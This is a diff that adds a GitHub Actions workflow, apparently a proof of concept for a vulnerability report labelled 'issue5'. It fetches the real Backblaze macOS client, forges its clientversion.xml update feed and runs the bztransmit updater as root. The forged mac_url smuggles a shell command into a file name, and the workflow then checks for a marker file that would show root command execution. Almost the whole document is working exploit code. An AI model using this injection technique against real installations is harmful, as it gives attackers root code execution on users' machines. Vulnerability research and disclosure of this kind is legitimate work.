@@ -1,0 +1,120 @@
+name: issue5-macos-observe
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  observe:
+    runs-on: macos-15-intel
+    timeout-minutes: 20
+    steps:
+      - name: Diagnostics
+        run: |
+          sw_vers
+          uname -a
+          id
+          sudo -n id
+          df -h /
+
+      - name: Download and extract genuine 10.0.4.1082 update payload
+        run: |
+          set -euo pipefail
+          WORK="$RUNNER_TEMP/issue5"
+          rm -rf "$WORK"
+          mkdir -p "$WORK/pkg" "$WORK/work"
+          cd "$WORK"
+          curl -fL --retry 3 -o bzinstall-mac-10.0.4.1082.zip "https://ca000.backblaze.com/api/install_backblaze?file=bzinstall-mac-10.0.4.1082.zip"
+          shasum -a 256 bzinstall-mac-10.0.4.1082.zip | tee zip.sha256
+          unzip -q -o bzinstall-mac-10.0.4.1082.zip -d pkg
+          ls -la pkg
+          pkgutil --expand-full pkg/modernPayload.pkg "$WORK/expanded"
+          ls -la "$WORK/expanded" | head -20
+          BZT="$(find "$WORK/expanded" -type f -name bztransmit | head -1)"
+          echo "BZT=$BZT"
+          if [ -z "$BZT" ]; then echo "could not locate bztransmit in modernPayload"; exit 1; fi
+          shasum -a 256 "$BZT"
+          cp "$BZT" "$WORK/bztransmit.extracted"
+          if [ -d "$WORK/expanded/Payload" ]; then
+            sudo ditto "$WORK/expanded/Payload" /
+          else
+            echo "expanded Payload directory not found; tree:"
+            find "$WORK/expanded" -maxdepth 3 -print | head -60
+          fi
+          sudo mkdir -p /Library/Backblaze.bzpkg/bzdata/bzupdates /Library/Backblaze.bzpkg/bzupdates
+          sudo cp "$BZT" /Library/Backblaze.bzpkg/bztransmit
+          sudo chmod 755 /Library/Backblaze.bzpkg/bztransmit
+          sudo xattr -dr com.apple.quarantine /Library/Backblaze.bzpkg 2>/dev/null || true
+          echo "staged bztransmit sha256:"
+          shasum -a 256 /Library/Backblaze.bzpkg/bztransmit
+          echo "library tree:"
+          sudo ls -la /Library/Backblaze.bzpkg | head -40
+
+      - name: Craft and install forged feed
+        run: |
+          set -euo pipefail
+          WORK="$RUNNER_TEMP/issue5"
+          cd "$WORK"
+          python3 - <<'PY'
+          import pathlib, re, urllib.request
+          live = urllib.request.urlopen("https://ca000.backblaze.com/api/clientversion.xml", timeout=30).read()
+          pathlib.Path("live-clientversion.xml").write_bytes(live)
+          s = live.decode("utf-8")
+          assert "<autoupdate" in s
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_version=")[^"]*(")', r'\g<1>99.0.0.1\g<2>', s, count=1)
+          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x&quot;;id&gt;bzproof;&quot;.zip'
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_url=")[^"]*(")', lambda m: m.group(1) + payload_attr + m.group(2), s2, count=1)
+          pathlib.Path("forged-clientversion.xml").write_text(s2)
+          print("changed lines:")
+          for a, b in zip(s.splitlines(), s2.splitlines()):
+              if a != b:
+                  print("OLD:", a)
+                  print("NEW:", b)
+          assert 'mac_version="99.0.0.1"' in s2
+          assert payload_attr in s2
+          PY
+          sudo cp forged-clientversion.xml /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          sudo cp forged-clientversion.xml /Library/Backblaze.bzpkg/bzupdates/clientversion.xml
+          sudo chmod 644 /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          ls -l /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          shasum -a 256 forged-clientversion.xml | tee forged.sha256
+
+      - name: Trigger bztransmit as root
+        run: |
+          set -uo pipefail
+          WORK="$RUNNER_TEMP/issue5"
+          cd "$WORK/work"
+          echo "cwd=$(pwd)"
+          sudo -n id
+          set +e
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -downloadautoupdateifappropriate > "$WORK/trigger.log" 2>&1
+          RC=$?
+          echo "bztransmit rc=$RC" | tee -a "$WORK/trigger.log"
+          set -e
+          echo "----- trigger.log -----"
+          cat "$WORK/trigger.log"
+          echo "----- marker search -----"
+          ls -la "$WORK/work"
+          find "$WORK/work" /Library/Backblaze.bzpkg /tmp -maxdepth 4 -name 'bzproof*' -ls 2>/dev/null || true
+          if [ -f "$WORK/work/bzproof" ]; then
+            stat -f 'uid=%u gid=%g size=%z mode=%Sp' "$WORK/work/bzproof" || true
+            cat "$WORK/work/bzproof" || true
+            shasum -a 256 "$WORK/work/bzproof" || true
+          fi
+          echo "----- bzupdates listing -----"
+          sudo ls -la /Library/Backblaze.bzpkg/bzdata/bzupdates /Library/Backblaze.bzpkg/bzupdates 2>&1 | head -100
+          echo "----- recent files -----"
+          sudo find /Library/Logs /Library/Backblaze.bzpkg -maxdepth 4 -type f -mmin -10 2>/dev/null | head -60
+
+      - name: Upload artifacts
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: issue5-macos-evidence
+          path: |
+            ${{ runner.temp }}/issue5/trigger.log
+            ${{ runner.temp }}/issue5/forged-clientversion.xml
+            ${{ runner.temp }}/issue5/live-clientversion.xml
+            ${{ runner.temp }}/issue5/zip.sha256
+            ${{ runner.temp }}/issue5/forged.sha256
